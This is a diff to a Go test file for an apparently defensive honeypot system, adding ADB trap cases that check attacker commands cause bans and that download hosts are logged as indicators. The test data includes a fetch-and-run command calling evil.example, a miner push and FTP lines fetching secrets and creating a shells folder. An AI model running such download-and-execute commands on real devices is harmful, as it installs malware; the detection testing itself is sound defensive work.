@@ -103,6 +103,8 @@ func TestLureWriteBans(t *testing.T) {
 		{"ftp", "del", "/www/index.html"},
 		{"ftp", "mkdir", "/www/shells"},
 		{"ftp", "get", "/backups/prod-secrets.json"},
+		{"adb", "exec", "cd /data/local/tmp && busybox wget http://evil.example/adb -O a"},
+		{"adb", "push", "/data/local/tmp/miner"},
 	}
 	for i, w := range writes {
 		b := testBrain(t)
@@ -142,6 +144,8 @@ func TestLureReadsDoNotBan(t *testing.T) {
 		{"imap", "fetch", "1 (RFC822)"},
 		{"ftp", "connect", ""},
 		{"ftp", "login", "backup / hunter2 (try 1)"},
+		{"adb", "connect", "host::features=cmd"},
+		{"adb", "open", "tcp:5555"},
 	}
 	b := testBrain(t)
 	b.cfg.LureBan = true
@@ -179,6 +183,33 @@ func TestMailRelayBans(t *testing.T) {
 	}
 	if len(p.Passwords) == 0 || p.Passwords[0] != "backup / hunter2" {
 		t.Fatalf("passwords %v", p.Passwords)
+	}
+}
+
+// An ADB shell command bans and its download URL lands in the profile IOCs.
+func TestADBExecIOC(t *testing.T) {
+	b := testBrain(t)
+	b.cfg.LureBan = true
+	b.onLure(`{"t":"2026-12-09T10:00:00Z","trap":"adb","ip":"3.4.5.8","action":"exec","detail":"cd /data/local/tmp && busybox wget http://evil.example/adb -O a && chmod +x a && ./a"}`)
+	waitFor(t, func() bool {
+		b.mu.Lock()
+		defer b.mu.Unlock()
+		return b.wk.Traps["adb"] != nil && b.wk.Traps["adb"].Bans == 1
+	})
+	b.mu.Lock()
+	defer b.mu.Unlock()
+	p := b.S.Profiles["3.4.5.8"]
+	if p == nil || !p.Tags["botnet"] {
+		t.Fatalf("profile %+v", p)
+	}
+	found := false
+	for _, h := range p.Hosts {
+		if h == "evil.example" {
+			found = true
+		}
+	}
+	if !found {
+		t.Fatalf("host IOC missing in %v", p.Hosts)
 	}
 }
 
